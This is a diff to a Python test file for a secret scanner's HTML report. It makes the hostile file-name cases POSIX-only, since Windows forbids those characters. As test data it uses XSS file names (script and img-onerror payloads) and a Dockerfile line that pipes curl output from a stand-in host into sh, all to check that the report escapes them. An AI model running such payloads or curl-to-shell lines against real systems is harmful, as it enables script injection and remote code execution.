@@ -119,8 +119,13 @@ def test_git_missing_gives_clear_error(repo, run_cli, monkeypatch):
 
 # ---------------------------------------------------------------- HTML (OZ-035)
 def _html_repo(write, tmp_path):
-    write('<script>alert(1).env', f"AWS_ACCESS_KEY_ID={KEY}\n")
-    write('x"><img src=x onerror=alert(1)>.env', f"AWS_ACCESS_KEY_ID={KEY}\n")
+    if os.name == "nt":
+        # Windows forbids < > " in file names: the hostile names cannot exist there, so the
+        # name-escaping half is covered on POSIX only; snippet escaping is still checked below.
+        write("plain.env", f"AWS_ACCESS_KEY_ID={KEY}\n")
+    else:
+        write('<script>alert(1).env', f"AWS_ACCESS_KEY_ID={KEY}\n")
+        write('x"><img src=x onerror=alert(1)>.env', f"AWS_ACCESS_KEY_ID={KEY}\n")
     write("Dockerfile", 'FROM alpine:3.20\nRUN curl -s https://x.example/"><img onerror=alert(1)> | sh\n')
 
 
@@ -136,11 +141,14 @@ def test_html_report_is_self_contained_and_escaped(write, tmp_path, run_cli):
     # yalnızca iki betik: JSON verisi + sayfa kodu
     assert len(re.findall(r"<script", page, re.I)) == 2 and len(re.findall(r"</script", page, re.I)) == 2
     assert "innerHTML" not in page
-    assert "\\u003cscript\\u003e" in page and "\\u003cimg" in page
+    assert "\\u003cimg" in page
+    if os.name != "nt":
+        assert "\\u003cscript\\u003e" in page
     # dış kaynak yok
     assert not re.search(r"""(src|href)\s*=\s*["']?https?://""", page)
     data = json.loads(re.search(r'id="zirh-data">(.*?)</script>', page, re.S).group(1))
-    assert any("<script>" in f["path"] for f in data["findings"])      # veri bozulmadan korunur
+    if os.name != "nt":
+        assert any("<script>" in f["path"] for f in data["findings"])      # veri bozulmadan korunur
 
 
 def test_html_masks_secret(write, tmp_path, run_cli):
